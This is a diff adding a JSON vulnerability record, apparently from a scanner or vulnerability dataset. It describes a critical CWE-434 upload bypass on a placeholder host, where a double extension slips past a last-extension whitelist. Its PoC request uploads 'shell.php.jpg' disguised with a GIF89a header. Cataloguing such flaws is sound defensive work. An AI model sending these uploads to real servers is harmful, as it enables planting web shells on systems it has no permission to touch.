@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0020",
+  "vuln_type": "file_upload",
+  "cwe": "CWE-434",
+  "title": "上传接口双扩展名绕过",
+  "severity": "critical",
+  "target": {"scheme": "https", "host": "upload.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://upload.example.com/api/upload",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "https://upload.example.com/"
+    },
+    "query": {},
+    "body": "filename=shell.php.jpg&content=GIF89a",
+    "client_ip": "198.51.100.44"
+  },
+  "description": "扩展名白名单仅校验末位，shell.php.jpg 可绕过"
+}
